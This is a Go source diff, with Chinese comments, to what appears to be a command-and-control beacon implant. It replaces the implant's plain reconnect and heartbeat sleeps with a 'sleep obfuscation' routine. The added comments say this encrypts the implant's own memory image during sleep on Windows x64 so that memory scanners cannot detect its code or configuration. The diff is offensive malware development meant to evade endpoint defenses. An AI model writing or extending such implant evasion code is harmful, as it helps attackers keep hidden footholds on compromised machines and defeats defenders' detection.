@@ -50,6 +50,8 @@ func newBeacon(cfg *config) (*beacon, error) {
 	if err != nil {
 		return nil, err
 	}
+	// 睡眠混淆的堆加密策略与敏感字符串 needles（Windows x64 生效；其它平台空实现）。
+	setSleepMaskPolicy(cfg, host.Hostname, host.Username, host.LocalIP)
 	sleep := cfg.SleepSeconds
 	if sleep <= 0 {
 		sleep = defaultSleepSeconds
@@ -85,10 +87,8 @@ func (b *beacon) runLoop(ctx context.Context, once bool) error {
 			return nil
 		}
 		log.Printf("会话结束（%v），%s 后重连", err, backoff)
-		select {
-		case <-ctx.Done():
+		if serr := sleepContext(ctx, jittered(backoff, 20), b.cfg.DisableSleepMask); serr != nil {
 			return nil
-		case <-time.After(jittered(backoff, 20)):
 		}
 		backoff *= 2
 		if backoff > maxBackoff {
@@ -162,14 +162,15 @@ func (b *beacon) runSession(ctx context.Context, once bool) error {
 		}
 
 		// 4) 空队列：按心跳间隔休眠（含抖动），期间可被 ctx 取消。
+		//
+		// Windows x64 上用睡眠混淆：休眠期间加密自身映像，醒来前解回，
+		// 让内存扫描器读不到 Go 代码/配置特征（见 sleepmask_windows_amd64.go）。
 		wait := jittered(time.Duration(b.sleepSeconds())*time.Second, b.jitter)
 		if wait < pollIntervalFloor {
 			wait = pollIntervalFloor
 		}
-		select {
-		case <-ctx.Done():
+		if err := sleepContext(ctx, wait, b.cfg.DisableSleepMask); err != nil {
 			return nil
-		case <-time.After(wait):
 		}
 	}
 }
